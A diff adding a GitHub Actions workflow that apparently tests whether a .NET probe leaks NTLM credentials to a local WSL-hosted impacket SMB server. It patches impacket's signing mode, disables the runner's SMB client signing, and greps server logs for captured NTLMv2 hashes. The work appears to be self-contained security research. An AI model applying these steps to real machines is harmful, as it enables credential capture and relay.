@@ -1,0 +1,170 @@
+name: ESC-H20 MAX R1 stock-signing NTLM + XPS navigation + TypeConverter members (inert)
+on:
+  workflow_dispatch:
+
+permissions:
+  contents: read
+
+jobs:
+  probe:
+    runs-on: windows-2025
+    timeout-minutes: 50
+    steps:
+      - uses: actions/checkout@v4
+        with:
+          ref: max-h20-r1-20261215T1000Z
+          persist-credentials: false
+
+      - name: Record runner and SMB client configuration
+        shell: pwsh
+        run: |
+          $ErrorActionPreference = 'Continue'
+          Write-Host "MXH20|ENV|utc=$((Get-Date).ToUniversalTime().ToString('O'))"
+          Write-Host "MXH20|ENV|whoami=$(whoami)"
+          Write-Host "MXH20|ENV|image=$env:ImageOS|$env:ImageVersion"
+          dotnet --list-sdks
+          dotnet --list-runtimes
+          $cfg = Get-SmbClientConfiguration
+          Write-Host "MXH20|SMBCLIENT|require=$($cfg.RequireSecuritySignature)|enable=$($cfg.EnableSecuritySignature)"
+
+      - name: Build and publish 10.0.13 win-x64 probe
+        shell: pwsh
+        run: |
+          $ErrorActionPreference = 'Stop'
+          dotnet publish esc-h20/max-r1/MaxH20Probe.csproj -c Release -r win-x64 --self-contained true -p:RuntimeFrameworkVersion=10.0.13 -o esc-h20/max-r1/out-10.0.13
+          Write-Host "MXH20|PUBLISH|pf_sha=$((Get-FileHash esc-h20/max-r1/out-10.0.13/PresentationFramework.dll -Algorithm SHA256).Hash)"
+          Write-Host "MXH20|PUBLISH|pf_fv=$((Get-Item esc-h20/max-r1/out-10.0.13/PresentationFramework.dll).VersionInfo.FileVersion)"
+
+      - name: Install WSL2 Ubuntu
+        timeout-minutes: 12
+        shell: pwsh
+        run: |
+          $ErrorActionPreference = 'Continue'
+          $distro = 'Ubuntu-24.04'
+          $raw = (& wsl.exe --list --quiet 2>&1 | Out-String) -replace "\x00", ''
+          Write-Host "MXH20|WSL|existing=$($raw -replace '\s+', ' ')"
+          if ($raw -notmatch [regex]::Escape($distro)) {
+            Write-Host "MXH20|WSL|install_begin"
+            & wsl.exe --install -d $distro --no-launch --web-download 2>&1 | ForEach-Object { Write-Host "MXH20|WSL|$_" }
+            Write-Host "MXH20|WSL|install_rc=$LASTEXITCODE"
+          }
+          $out = (& wsl.exe -d $distro -u root -- bash -lc "id; hostname -I" 2>&1 | Out-String)
+          Write-Host "MXH20|WSL|root_info=$($out -replace '\s+', ' ')"
+
+      - name: Install impacket in WSL and patch SMB2 negotiate signing
+        timeout-minutes: 15
+        shell: pwsh
+        run: |
+          $ErrorActionPreference = 'Continue'
+          $distro = 'Ubuntu-24.04'
+          $cmd = @'
+set -e
+apt-get update -qq
+apt-get install -y -qq python3-venv >/dev/null
+python3 -m venv /tmp/mxh20venv
+/tmp/mxh20venv/bin/pip install -q --no-input impacket
+SITE=$(/tmp/mxh20venv/bin/python -c "import impacket,os;print(os.path.dirname(impacket.__file__))")
+echo "SITE=$SITE"
+BEFORE=$(grep -n "respSMBCommand\['SecurityMode'\] = 1" "$SITE/smbserver.py" | head -1)
+echo "BEFORE=$BEFORE"
+sed -i "0,/respSMBCommand\['SecurityMode'\] = 1/s//respSMBCommand['SecurityMode'] = 3/" "$SITE/smbserver.py"
+AFTER=$(grep -n "respSMBCommand\['SecurityMode'\]" "$SITE/smbserver.py" | head -3)
+echo "AFTER=$AFTER"
+/tmp/mxh20venv/bin/python -c "from impacket import smbserver; print('IMPACKET_OK')"
+'@
+          $b64 = [Convert]::ToBase64String([Text.Encoding]::UTF8.GetBytes($cmd))
+          & wsl.exe -d $distro -u root -- bash -lc "echo $b64 | base64 -d > /tmp/mxh20setup.sh; sed -i 's/\r$//' /tmp/mxh20setup.sh; bash /tmp/mxh20setup.sh" 2>&1 | ForEach-Object { Write-Host "MXH20|SETUP|$_" }
+          Write-Host "MXH20|SETUP|exit=$LASTEXITCODE"
+
+      - name: Run stock-signing and signing-disabled matrices
+        shell: pwsh
+        run: |
+          $ErrorActionPreference = 'Continue'
+          $distro = 'Ubuntu-24.04'
+          $ws = $env:GITHUB_WORKSPACE
+          $wslWs = '/mnt/' + $ws.Substring(0, 1).ToLower() + $ws.Substring(2).Replace('\', '/')
+          $scriptWsl = "$wslWs/esc-h20/max-r1/wsl-smb-required.py"
+          $outWin = Join-Path $PWD 'esc-h20/max-r1/wsl-smb-stdout.log'
+          $errWin = Join-Path $PWD 'esc-h20/max-r1/wsl-smb-stderr.log'
+          Remove-Item $outWin -ErrorAction SilentlyContinue
+          Remove-Item $errWin -ErrorAction SilentlyContinue
+
+          $ipOut = (& wsl.exe -d $distro -u root -- bash -lc "hostname -I" 2>&1 | Out-String).Trim()
+          $wslIp = ($ipOut -split '\s+')[0]
+          Write-Host "MXH20|WSL|ip=$wslIp"
+          if ([string]::IsNullOrWhiteSpace($wslIp)) { throw 'no WSL IP' }
+          $o = $wslIp.Split('.')
+          if ($o.Length -ne 4) { throw "unexpected WSL IP $wslIp" }
+          $alias = 200..212 | ForEach-Object { "$($o[0]).$($o[1]).$($o[2]).$_" }
+          Write-Host "MXH20|WSL|aliases=$($alias -join ',')"
+          $addCmd = ($alias | ForEach-Object { "ip addr add $_/32 dev eth0 2>&1 || true;" }) -join ' '
+          & wsl.exe -d $distro -u root -- bash -lc $addCmd 2>&1 | ForEach-Object { Write-Host "MXH20|WSL|aliasadd|$_" }
+
+          $checks = (& wsl.exe -d $distro -u root -- bash -lc "ls -l $scriptWsl; /tmp/mxh20venv/bin/python -c 'import impacket; print(123)'" 2>&1 | Out-String)
+          Write-Host "MXH20|WSL|script_check=$($checks -replace '\s+', ' ')"
+
+          $proc = Start-Process -FilePath "wsl.exe" -ArgumentList @("-d", $distro, "-u", "root", "--", "/tmp/mxh20venv/bin/python", "-u", $scriptWsl) -NoNewWindow -PassThru -RedirectStandardOutput $outWin -RedirectStandardError $errWin
+          Write-Host "MXH20|WSL|server_winpid=$($proc.Id)"
+          $ready = $false
+          for ($i = 0; $i -lt 80; $i++) {
+            Start-Sleep -Milliseconds 500
+            try {
+              $tc = New-Object System.Net.Sockets.TcpClient
+              $ar = $tc.BeginConnect($wslIp, 445, $null, $null)
+              if ($ar.AsyncWaitHandle.WaitOne(500)) { $tc.EndConnect($ar); $ready = $true; $tc.Close(); break }
+              $tc.Close()
+            } catch { }
+          }
+          Write-Host "MXH20|WSL|server_ready=$ready"
+
+          $cfg0 = Get-SmbClientConfiguration
+          Write-Host "MXH20|PHASE|A|begin|stock_signing_require=$($cfg0.RequireSecuritySignature)|enable=$($cfg0.EnableSecuritySignature)"
+          & .\esc-h20\max-r1\out-10.0.13\MaxH20Probe.exe direct $alias[0] $alias[1] $alias[3] $alias[4] 2>&1 | ForEach-Object { Write-Host $_ }
+          Write-Host "MXH20|PHASE|A|direct_exit=$LASTEXITCODE"
+          & .\esc-h20\max-r1\out-10.0.13\MaxH20Probe.exe xps $alias[5] noclick 2>&1 | ForEach-Object { Write-Host $_ }
+          Write-Host "MXH20|PHASE|A|xps_noclick_exit=$LASTEXITCODE"
+          & .\esc-h20\max-r1\out-10.0.13\MaxH20Probe.exe xps $alias[6] click 2>&1 | ForEach-Object { Write-Host $_ }
+          Write-Host "MXH20|PHASE|A|xps_click_exit=$LASTEXITCODE"
+          Start-Sleep -Seconds 6
+          Write-Host "MXH20|SERVER|A_BEGIN"
+          Get-Content $outWin -ErrorAction SilentlyContinue | ForEach-Object { Write-Host "MXH20|SMBSRV|$_" }
+          Write-Host "MXH20|SERVER|A_END"
+          Write-Host "MXH20|SERVERERR|A_BEGIN"
+          Get-Content $errWin -ErrorAction SilentlyContinue | ForEach-Object { Write-Host "MXH20|SMBSRVERR|$_" }
+          Write-Host "MXH20|SERVERERR|A_END"
+
+          $cfg1 = Get-SmbClientConfiguration
+          Write-Host "MXH20|PHASE|B|disable_signing|before_require=$($cfg1.RequireSecuritySignature)|before_enable=$($cfg1.EnableSecuritySignature)"
+          Set-SmbClientConfiguration -RequireSecuritySignature $false -EnableSecuritySignature $false -Force -ErrorAction Continue
+          $cfg2 = Get-SmbClientConfiguration
+          Write-Host "MXH20|PHASE|B|signing|after_require=$($cfg2.RequireSecuritySignature)|after_enable=$($cfg2.EnableSecuritySignature)"
+          & .\esc-h20\max-r1\out-10.0.13\MaxH20Probe.exe direct $alias[7] $alias[8] $alias[9] $alias[10] 2>&1 | ForEach-Object { Write-Host $_ }
+          Write-Host "MXH20|PHASE|B|direct_exit=$LASTEXITCODE"
+          Start-Sleep -Seconds 6
+          Write-Host "MXH20|SERVER|B_BEGIN"
+          Get-Content $outWin -ErrorAction SilentlyContinue | ForEach-Object { Write-Host "MXH20|SMBSRV|$_" }
+          Write-Host "MXH20|SERVER|B_END"
+          Write-Host "MXH20|SERVERERR|B_BEGIN"
+          Get-Content $errWin -ErrorAction SilentlyContinue | ForEach-Object { Write-Host "MXH20|SMBSRVERR|$_" }
+          Write-Host "MXH20|SERVERERR|B_END"
+
+          if ($cfg0.RequireSecuritySignature -or $cfg0.EnableSecuritySignature) {
+            Set-SmbClientConfiguration -RequireSecuritySignature ([bool]$cfg0.RequireSecuritySignature) -EnableSecuritySignature ([bool]$cfg0.EnableSecuritySignature) -Force -ErrorAction Continue
+            $cfg3 = Get-SmbClientConfiguration
+            Write-Host "MXH20|RESTORE|require=$($cfg3.RequireSecuritySignature)|enable=$($cfg3.EnableSecuritySignature)"
+          }
+
+          $matches = Select-String -Path $outWin -Pattern 'AUTHENTICATE_MESSAGE|authenticated successfully|^[^ ]*::[^:]*:[0-9a-f]{16}:' -ErrorAction SilentlyContinue
+          Write-Host "MXH20|NTLM|match_count=$($matches.Count)"
+          $matches | Select-Object -First 60 | ForEach-Object { Write-Host "MXH20|NTLM|$($_.Line)" }
+
+          & wsl.exe -d $distro -u root -- pkill -f wsl-smb-required.py 2>&1 | ForEach-Object { Write-Host "MXH20|WSL|pkill|$_" }
+          Stop-Process -Id $proc.Id -Force -ErrorAction SilentlyContinue
+          exit 0
+
+      - name: Summary
+        if: always()
+        shell: pwsh
+        run: |
+          Add-Content -Path $env:GITHUB_STEP_SUMMARY -Value '### ESC-H20 MAX R1 - stock-signing NTLMv2 + XPS navigation + TypeConverter members (inert)'
+          Add-Content -Path $env:GITHUB_STEP_SUMMARY -Value 'WSL2 Ubuntu SMB server inside the same Aeora runner; no third-party host is contacted.'
